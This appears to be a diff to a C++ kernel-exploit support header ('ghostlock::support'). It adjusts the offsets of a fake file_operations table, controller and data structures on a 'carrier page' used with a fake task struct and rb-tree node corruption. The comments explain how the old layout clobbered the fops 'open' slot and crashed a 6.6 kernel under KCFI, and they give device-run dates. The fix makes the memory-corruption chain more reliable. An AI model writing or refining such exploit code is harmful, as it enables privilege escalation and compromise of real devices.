@@ -127,15 +127,24 @@ namespace ghostlock::support {
      * FIRST 4 KiB page: 2026-12-01 device run (disarm skipped) walked a head
      * pointing at page+0x7060 whose bytes were zero — the skb copy covers the
      * first page only, which is why the route's structures below 0x1000 work
-     * and a 0x7000 carrier does not. 0x800 is above the fake task's highest
-     * used field (uclamp at +0x358 => 0x758) and below 0x1000; the tcp layout
-     * needs 0xe80..0x6888 and does not use this carrier. The format string
-     * sits at 0x800, the fake fops table at 0x820, controller C at 0x860 and
-     * data D at 0x8e0. */
+     * and a 0x7000 carrier does not. The tcp layout needs 0xe80..0x6888 and
+     * does not use this carrier. The format string sits at 0x800, the fake
+     * fops table at 0x820, controller C at 0x8a0 and data D at 0x900.
+     *
+     * C must NOT be at fops+0x40 (it was 0x860 = 0x820+0x40 until 2026-12-04).
+     * The insert's parked write erases the page pi node whose parent is the
+     * value &C.list = C+0x18; __rb_change_child's collateral then stores at
+     * parent+0x8/+0x10 = C+0x20/C+0x28. With C = fops+0x40 that is exactly
+     * fops+0x60/+0x68, and +0x68 is `file_operations.open`: the insert's own
+     * store clobbers the (unused, zero) open slot with the write target, and
+     * the first misc_open of the carrier node calls that data address. On 6.6
+     * this is a KCFI fatal exception (measured 2026-12-04); the 0x40 distance
+     * is the bug, not the carrier concept. At fops+0x80 the collateral lands
+     * in the unused fops slots +0xa0/+0xa8 and `open` stays zero. */
     inline constexpr uint32_t kCarrierPageOff = 0x800;
     inline constexpr uint32_t kCarrierFopsOff = 0x820;
-    inline constexpr uint32_t kCarrierCOff = 0x860;
-    inline constexpr uint32_t kCarrierDOff = 0x8e0;
+    inline constexpr uint32_t kCarrierCOff = 0x8a0;
+    inline constexpr uint32_t kCarrierDOff = 0x900;
 
     void arm_carrier_page(const CarrierPagePlan &plan);
 
